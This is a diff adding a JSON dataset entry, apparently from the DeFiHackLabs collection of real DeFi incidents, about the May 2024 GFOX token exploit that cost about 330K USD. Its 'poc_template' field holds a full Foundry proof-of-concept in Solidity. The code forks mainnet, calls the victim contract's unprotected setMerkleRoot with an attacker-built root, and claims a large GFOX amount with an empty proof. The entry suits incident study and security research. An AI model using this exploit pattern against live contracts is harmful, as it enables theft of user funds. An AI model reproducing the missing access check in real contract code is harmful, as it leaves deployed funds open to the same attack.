@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240510_gfox",
+  "slug": "gfox_swc103accesscon",
+  "vuln_type": "SWC-103-Access-Control",
+  "protocol_name": "GFOX",
+  "attack_date": "2024-05-10",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "GFOX - lack of access control - Lost: 330K USD - Lost: 330K USD",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\nimport \"forge-std/console.sol\";\n\n// @KeyInfo - Total Lost : 330K\n// Attacker : https://etherscan.io/address/0xFcE19F8f823759b5867ef9a5055A376f20c5E454\n// Attack Contract : https://etherscan.io/address/0x86C68d9e13d8d6a70b6423CEB2aEdB19b59F2AA5\n// Vulnerable Contract : https://etherscan.io/address/0x47c4b3144de2c87a458d510c0c0911d1903d1686\n// Attack Tx : https://etherscan.io/tx/0x12fe79f1de8aed0ba947cec4dce5d33368d649903cb45a5d3e915cc459e751fc\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0x47c4b3144de2c87a458d510c0c0911d1903d1686#code\n\n// @Analysis\n// Post-mortem : https://neptunemutual.com/blog/how-was-galaxy-fox-token-exploited/\n// Twitter Guy : https://twitter.com/CertiKAlert/status/1788751142144401886\n// Hacking God :\npragma solidity ^0.8.0;\n\ninterface IVictim {\n    function setMerkleRoot(\n        bytes32 _merkleRoot\n    ) external;\n\n    function claim(address to, uint256 amount, bytes32[] calldata proof) external;\n}\n\ncontract GFOXExploit is Test {\n    uint256 blocknumToForkFrom = 19_835_924;\n    IERC20 private gfox;\n    IVictim private victim;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", blocknumToForkFrom);\n        gfox = IERC20(0x8F1CecE048Cade6b8a05dFA2f90EE4025F4F2662);\n        victim = IVictim(0x11A4a5733237082a6C08772927CE0a2B5f8A86B6);\n    }\n\n    modifier balanceLog() {\n        emit log_named_decimal_uint(\"Attacker GFOX Balance Before exploit\", getBalance(gfox), 18);\n        _;\n        emit log_named_decimal_uint(\"Attacker GFOX Balance After exploit\", getBalance(gfox), 18);\n    }\n\n    function testExploit() external balanceLog {\n        //implement exploit code here\n        // the amount of GFOX to be transferred\n        uint256 amount = 1_780_453_099_185_000_000_000_000_000;\n        // set the merkle root\n        bytes32 root = _merkleRoot(address(this), amount);\n        victim.setMerkleRoot(root);\n        // claim the GFOX\n        victim.claim(address(this), amount, new bytes32[](0));\n    }\n\n    function _merkleRoot(address to, uint256 amount) internal pure returns (bytes32) {\n        return keccak256(abi.encodePacked(to, amount));\n    }\n\n    function getBalance(\n        IERC20 token\n    ) private view returns (uint256) {\n        return token.balanceOf(address(this));\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-05/GFOX_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "330K USD"
+  }
+}
